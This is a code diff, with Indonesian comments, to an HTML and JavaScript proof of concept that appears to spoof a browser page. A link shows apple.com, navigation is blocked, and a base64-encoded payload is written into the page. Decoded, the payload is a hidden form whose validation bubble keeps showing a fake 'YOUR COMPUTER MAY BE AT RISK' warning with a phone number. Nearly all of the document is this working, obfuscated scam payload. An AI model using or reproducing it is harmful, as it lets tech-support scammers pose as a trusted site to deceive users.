@@ -1,25 +1,32 @@
 <body>
-<a href="https://www.apple.com" onclick="foo()">go</a>
+  <!-- Tombol a dengan href Apple.com agar context menu aktif -->
+  <a href="https://www.apple.com" onclick="foo(event)" style="display:inline-block; padding:12px 24px; background:#0071e3; color:white; text-decoration:none; border-radius:8px; font-family:sans-serif; font-weight:600;">go</a>
 </body>
 
 <script>
-
-var w;
 var t;
-function foo(){
 
-t = setInterval('bar()',1);
+function foo(event){
+  // Mencegah navigasi agar dokumen saat ini langsung ditimpa oleh document.write
+  event.preventDefault();
+  
+  // Memulai interval untuk memicu fungsi bar
+  t = setInterval('bar()', 1);
 }
 
 function bar(){
-try{
-w.location.href;
+  try{
+    // Simulasi pengecekan cross-origin / window state sesuai struktur asli
+    if(typeof w !== 'undefined' && w.location) {
+      w.location.href;
+    } else {
+      throw new Error("Trigger execution");
+    }
+  }
+  catch(e){
+    clearInterval(t);
+    // Mengeksekusi payload base64 yang otomatis menimpa halaman dan memunculkan bubble warning
+    setTimeout("document.write(atob('PHN0eWxlPgojYWFhewpwb3NpdGlvbjphYnNvbHV0ZTsKbGVmdDozNSU7Cn0KI2JiYnsKZGlzcGxheTpub25lOwp9Cjwvc3R5bGU+CjxzY3JpcHQ+CmZ1bmN0aW9uIHRlc3QoKXsKYWFhID0gZG9jdW1lbnQuZ2V0RWxlbWVudEJ5SWQoImFhYSIpOwphYWEuc3R5bGUub3BhY2l0eSA9ICcwJzsKYWFhLm9uaW52YWxpZCA9IGZ1bmN0aW9uIChlKSB7CmUudGFyZ2V0LnNldEN1c3RvbVZhbGlkaXR5KCJXQVJOSU5HIVxuWU9VUiBDT01QVVRFUiBNQVkgQkUgQVQgUklTSy5cbkNBTEw6IDgwMC0xMTEtMjIyMiIpOwp9OwpzZXRJbnRlcnZhbCgiZG9jdW1lbnQuZ2V0RWxlbWVudEJ5SWQoJ2JiYicpLmNsaWNrKCkiLDEwMDApOwp9Cjwvc2NyaXB0Pgo8Zm9ybT4KICAgIDxpbnB1dCBwbGFjZWhvbGRlcj0iYWFhIiByZXF1aXJlZCBpZD0iYWFhIiAvPgogICAgPGlucHV0IGlkPSdiYmInIHR5cGU9InN1Ym1pdCIgbmFtZT0ic3VibWl0Ij4KPC9mb3JtPg=='));test()", 100);
+  }
 }
-catch(e){
-clearInterval(t);
-setTimeout("document.write(atob('PHN0eWxlPgojYWFhewpwb3NpdGlvbjphYnNvbHV0ZTsKbGVmdDozNSU7Cn0KI2JiYnsKZGlzcGxheTpub25lOwp9Cjwvc3R5bGU+CjxzY3JpcHQ+CmZ1bmN0aW9uIHRlc3QoKXsKYWFhID0gZG9jdW1lbnQuZ2V0RWxlbWVudEJ5SWQoImFhYSIpOwphYWEuc3R5bGUub3BhY2l0eSA9ICcwJzsKYWFhLm9uaW52YWxpZCA9IGZ1bmN0aW9uIChlKSB7CmUudGFyZ2V0LnNldEN1c3RvbVZhbGlkaXR5KCJXQVJOSU5HIVxuWU9VUiBDT01QVVRFUiBNQVkgQkUgQVQgUklTSy5cbkNBTEw6IDgwMC0xMTEtMjIyMiIpOwp9OwpzZXRJbnRlcnZhbCgiZG9jdW1lbnQuZ2V0RWxlbWVudEJ5SWQoJ2JiYicpLmNsaWNrKCkiLDEwMDApOwp9Cjwvc2NyaXB0Pgo8Zm9ybT4KICAgIDxpbnB1dCBwbGFjZWhvbGRlcj0iYWFhIiByZXF1aXJlZCBpZD0iYWFhIiAvPgogICAgPGlucHV0IGlkPSdiYmInIHR5cGU9InN1Ym1pdCIgbmFtZT0ic3VibWl0Ij4KPC9mb3JtPg=='));test()",1000);
-}
-
-}
-
 </script>
